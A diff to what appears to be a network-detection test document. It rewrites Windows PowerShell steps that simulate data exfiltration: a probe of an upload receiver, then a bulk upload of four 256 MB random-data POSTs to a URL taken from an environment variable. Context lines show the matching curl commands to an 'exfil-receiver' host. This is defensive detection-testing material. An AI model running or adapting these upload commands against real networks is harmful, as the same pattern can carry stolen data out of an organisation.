@@ -47,7 +47,18 @@ curl -sSL -o /dev/null -w '%{http_code}' https://exfil-receiver.testmynids.org/u
 **windows**
 
 ```bash
-Invoke-WebRequest -Uri https://exfil-receiver.testmynids.org/upload -Method Head -UseBasicParsing
+[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::SecurityProtocol -bor 3072
+$u = $env:CORTEXSIM_EXFIL_URL
+if ($u -notmatch '^https?://') {
+  Write-Error 'cortexsim-ndr-005: CORTEXSIM_EXFIL_URL must name an http(s) upload receiver you control. Nothing was sent.'
+  exit 1
+}
+try {
+  $r = Invoke-WebRequest -Uri $u -Method Head -UseBasicParsing -TimeoutSec 15
+  Write-Host ('cortexsim-ndr-005-receiver-probe status=' + [int]$r.StatusCode)
+} catch {
+  Write-Host ('cortexsim-ndr-005-receiver-probe answered: ' + $_.Exception.Message)
+}
 ```
 
 </details>
@@ -95,7 +106,36 @@ for i in $(seq 1 4); do dd if=/dev/urandom bs=1m count=256 2>/dev/null | curl -s
 **windows**
 
 ```bash
-1..4 | ForEach-Object { Invoke-WebRequest -Uri https://exfil-receiver.testmynids.org/upload -Method POST -Body ([byte[]]::new(268435456)) -UseBasicParsing }
+[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::SecurityProtocol -bor 3072
+$u = $env:CORTEXSIM_EXFIL_URL
+if ($u -notmatch '^https?://') {
+  Write-Error 'cortexsim-ndr-005: CORTEXSIM_EXFIL_URL must name an http(s) upload receiver you control. Nothing was sent.'
+  exit 1
+}
+$buf = New-Object byte[] 4194304
+(New-Object System.Random).NextBytes($buf)
+$sent = 0
+foreach ($n in 1..4) {
+  try {
+    $req = [System.Net.WebRequest]::Create($u)
+    $req.Method = 'POST'
+    $req.ContentType = 'application/octet-stream'
+    $req.ContentLength = 268435456
+    $req.AllowWriteStreamBuffering = $false
+    $req.Timeout = 600000
+    $req.ReadWriteTimeout = 600000
+    $s = $req.GetRequestStream()
+    foreach ($i in 1..64) { $s.Write($buf, 0, $buf.Length) }
+    $s.Close()
+    $sent++
+    try { $req.GetResponse().Close() }
+    catch { Write-Host ('cortexsim-ndr-005 request ' + $n + ' sent; receiver answered: ' + $_.Exception.Message) }
+  } catch {
+    Write-Error ('cortexsim-ndr-005 request ' + $n + ' failed: ' + $_.Exception.Message)
+  }
+}
+Write-Host ('cortexsim-ndr-005-bulk-upload requests_sent=' + $sent + ' of 4 bytes_each=268435456')
+if ($sent -lt 4) { exit 1 }
 ```
 
 </details>
